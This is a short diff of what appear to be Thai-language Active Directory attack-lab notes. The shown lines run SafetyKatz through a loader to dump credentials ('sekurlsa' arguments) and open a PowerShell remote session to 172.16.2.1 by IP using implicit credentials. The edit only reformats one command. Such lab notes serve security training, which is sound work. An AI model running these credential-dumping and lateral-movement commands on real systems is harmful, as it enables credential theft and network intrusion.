@@ -40,8 +40,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::evasive
 
 # Step 3: เชื่อมต่อผ่าน IP (ห้ามใช้ชื่อ domain เด็ดขาด)
 Set-Item WSMan:\localhost\Client\TrustedHosts 172.16.2.1
-Enter-PSSession -ComputerName 172.16.2.1 `
--Authentication NegotiateWithImplicitCredential
+Enter-PSSession -ComputerName 172.16.2.1 -Authentication NegotiateWithImplicitCredential
 ```
 
 > Registry key ทำหน้าที่อะไร?
